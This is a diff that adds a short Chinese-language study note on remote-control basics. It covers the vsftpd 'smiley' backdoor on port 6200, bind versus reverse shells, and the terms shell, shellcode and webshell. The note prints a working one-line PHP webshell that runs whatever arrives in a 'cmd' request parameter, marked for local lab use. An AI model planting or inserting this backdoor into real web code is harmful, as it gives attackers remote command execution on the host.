@@ -1,0 +1,25 @@
+---
+title: 远程控制基础
+date: 2026-12-04
+tags: [shell, webshell, lab]
+---
+
+vsftpd 笑脸漏洞触发后临时开放 6200 端口，通过 shell 接收命令，是最小的远程控制入口。
+
+- **正向连接**：攻击端主动连目标，受 NAT、内网和防火墙限制。
+- **反向连接**：目标主动回连攻击端监听端口，可绕开入站限制，也是 reverse_tcp 的思路。
+
+- **Shell**：命令解析器，如 cmd。
+- **Shellcode**：用于漏洞利用的机器码。
+- **Webshell**：网页后门。
+
+一句话木马（仅限本地靶场）：
+
+```php
+<?php system($_REQUEST['cmd']); ?>
+通过  cmd  参数传入命令，前提是文件已上传到可访问、可解析的目录。
+![](/asset/img/te1.png)
+![](/asset/img/te2.png)
+![](/asset/img/te3.png)
+![](/asset/img/te4.png)
+![](/asset/img/te5.png)
